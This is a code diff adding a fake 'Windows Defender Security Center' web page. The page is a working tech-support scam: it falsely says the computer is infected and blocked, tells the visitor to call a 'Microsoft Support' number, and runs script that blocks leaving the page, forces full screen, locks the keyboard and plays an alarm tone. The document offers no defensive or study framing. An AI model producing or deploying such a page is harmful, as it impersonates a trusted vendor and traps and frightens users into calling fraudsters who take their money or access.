@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<meta charset="utf-8">
+<title>Windows Defender – Security Warning</title>
+<style>body{background:#0b5cad;color:#fff;font-family:Segoe UI,sans-serif;padding:30px}</style>
+<h1>Windows Defender Security Center</h1>
+<p>Access to this PC has been blocked for security reasons. Your computer has been infected:
+Trojan spyware detected. Do not close this window or restart your computer.</p>
+<p>Call Microsoft Support immediately: <strong>+1 (888) 555-0199</strong> (Toll Free)</p>
+<button id="go">Scan now</button>
+<script>
+  // The usual traps: full screen, keyboard lock, "Leave site?" loop, alarm sound, alert loop.
+  window.addEventListener('beforeunload', (e) => { e.preventDefault(); e.returnValue = ''; });
+  document.getElementById('go').onclick = async () => {
+    try { await document.documentElement.requestFullscreen(); } catch (_) {}
+    try { await navigator.keyboard.lock(); } catch (_) {}
+    try { const ctx = new AudioContext(); const o = ctx.createOscillator(); o.connect(ctx.destination); o.start(); } catch (_) {}
+  };
+</script>
